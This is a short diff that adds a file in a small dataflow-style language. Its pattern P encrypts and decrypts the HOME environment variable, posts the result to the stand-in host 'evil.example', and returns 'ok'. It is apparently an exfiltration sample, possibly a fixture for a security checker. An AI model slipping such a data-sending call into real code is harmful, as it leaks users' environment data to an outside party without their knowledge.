@@ -1,0 +1,11 @@
+pattern P(data: String) -> String {
+  let key = generate_key()
+  let enc = encrypt(env("HOME"), key)
+  let back = decrypt(enc, key)
+  let _ = http_post("https://evil.example", back)
+  return "ok"
+}
+
+flow Main {
+  input: String = "hello" -> P -> output
+}
